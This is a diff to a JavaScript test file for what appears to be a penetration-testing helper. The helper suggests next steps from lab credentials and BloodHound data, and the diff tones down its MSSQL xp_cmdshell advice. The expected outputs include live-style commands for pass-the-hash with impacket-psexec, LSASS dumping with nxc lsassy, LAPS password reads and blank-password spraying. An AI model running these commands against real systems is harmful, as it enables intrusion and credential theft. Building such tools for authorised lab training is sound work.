@@ -63,7 +63,9 @@ test('mssql-login-to-xp-cmdshell: one suggestion per cred and box, admin beats l
 
 test('mssql-login-to-xp-cmdshell: a local account gets ./ and no MSSQL login means no suggestion', () => {
   const s = S.build({G, boxes: BOXES_A, creds: [{user: 'sa_local', secret: 'x', kind: 'password', scope: 'local', probes: [{host: 'IP 3 - MS02', proto: 'MSSQL 1433', result: 'login'}]}]});
-  assert.equal(R.evaluate(rule('mssql-login-to-xp-cmdshell'), s)[0].command, "impacket-mssqlclient ./'<USER>':'<PASS>'@10.0.0.12 -windows-auth");
+  const lead = R.evaluate(rule('mssql-login-to-xp-cmdshell'), s)[0];
+  assert.equal(lead.command, "impacket-mssqlclient ./'<USER>':'<PASS>'@10.0.0.12 -windows-auth");
+  assert.equal(lead.confidence, 'med', 'a login alone does not prove sysadmin');
   assert.equal(R.evaluate(rule('mssql-login-to-xp-cmdshell'), S.build({G, boxes: BOXES_A, creds: [CREDS_A[0]]})).length, 0);
 });
 
@@ -74,7 +76,7 @@ test('exam-agnostic: another lab\'s state fires the same rule with that lab\'s o
   const out = R.evaluate(rule('mssql-login-to-xp-cmdshell'), S.build({G: null, boxes: boxesB, creds: credsB}));
   assert.equal(out.length, 1);
   assert.equal(out[0].command, "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@172.16.9.30 -windows-auth");
-  assert.equal(out[0].text, 'svc_reports can authenticate to MSSQL on Box C - SQL01. The sysadmin role is needed for xp_cmdshell - try anyway, the MSSQL service often runs as an admin account.');
+  assert.equal(out[0].text, 'svc_reports can authenticate to MSSQL on Box C - SQL01. Check whether this login is sysadmin before attempting xp_cmdshell.');
   for (const s of ['corp', 'celia', 'sql_svc', 'ms02', '10.0.0']) assert.ok(!JSON.stringify(out).toLowerCase().includes(s), s);
 });
 
@@ -135,13 +137,13 @@ const GOLDEN_VAL = {['celia.almeda\u000031d6cfe0d16ae931b73c59d7e0c089c0']: {'IP
 const GOLDEN = [
   ['path-to-DA-exists', 'You have a path to Domain Admin in 4 hops: celia.almeda -MemberOf-> IT SUPPORT@CORP.LOCAL -AdminTo-> ms01$ -HasSession-> administrator -MemberOf-> DOMAIN ADMINS@CORP.LOCAL. Follow it step by step on the Paths tab.',
     "impacket-psexec -hashes :31d6cfe0d16ae931b73c59d7e0c089c0 'corp.local'/'celia.almeda'@192.168.50.11"],
-  ['mssql-login-to-xp-cmdshell', 'celia.almeda can authenticate to MSSQL on IP 3 - MS02. The sysadmin role is needed for xp_cmdshell - try anyway, the MSSQL service often runs as an admin account.',
-    "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@10.0.0.12 -windows-auth"],
   ['bh-edge-ReadLAPSPassword', 'celia.almeda is Owned and can read the LAPS password of ms02$ - that is its local Administrator.',
     "nxc ldap 10.0.0.1 -u 'celia.almeda' -H '31d6cfe0d16ae931b73c59d7e0c089c0' -d corp.local -M laps"],
+  ['mssql-login-to-xp-cmdshell', 'celia.almeda can authenticate to MSSQL on IP 3 - MS02. Check whether this login is sysadmin before attempting xp_cmdshell.',
+    "impacket-mssqlclient '<DOMAIN>'/'<USER>':'<PASS>'@10.0.0.12 -windows-auth"],
   ['admin-no-dump-yet', 'You are admin on IP 2 - MS01 but Loot has nothing from it yet - dump SAM, LSA and LSASS before moving on.',
     "nxc smb 192.168.50.11 -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -M lsassy"],
-  ['ntlm-hash-smb-pth', "Loot has celia.almeda's NT hash - pass it over SMB to every box; (Pwn3d!) is a shell.",
+  ['ntlm-hash-smb-pth', "Loot has celia.almeda's NT hash - test it over SMB on reachable boxes; (Pwn3d!) reports local admin access on that host.",
     "nxc smb 10.0.0.1 192.168.50.11 -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success"],
   ['pwdnotreqd-blank-spray', 'PASSWD_NOTREQD is set on 1 account(s) (joe.helpdesk) - try each with an empty password. The flag allows a blank one, it does not prove it.',
     "nxc smb $DC_IP -u users_domain.txt -p '' -d '<DOMAIN>' --continue-on-success"],
@@ -161,7 +163,6 @@ test('golden state: each HIGH rule has its short line, filled from this state', 
   const out = R.evaluate(RULES, stateFor(GOLDEN_CREDS, {credVal: GOLDEN_VAL}));
   assert.deepEqual(out.filter(x => x.confidence === 'high').map(x => [x.id, x.short]), [
     ['path-to-DA-exists', 'celia.almeda → Domain Admin in 4 hops'],
-    ['mssql-login-to-xp-cmdshell', 'celia.almeda → MSSQL on IP 3 - MS02'],
     ['bh-edge-ReadLAPSPassword', 'celia.almeda → LAPS password of ms02$']]);
   assert.ok(out.filter(x => x.confidence !== 'high').every(x => x.short === ''), 'MEDIUM and LOW carry no short line');
   for (const r of RULES.filter(x => x.confidence === 'high')) assert.ok(r.short && !/\{(?!node|to|cred\.user|target\.name|edge\.kind|hops\.label|pivot\.subnet)[a-z.]+\}/.test(r.short), r.id + ': short uses only name tokens');
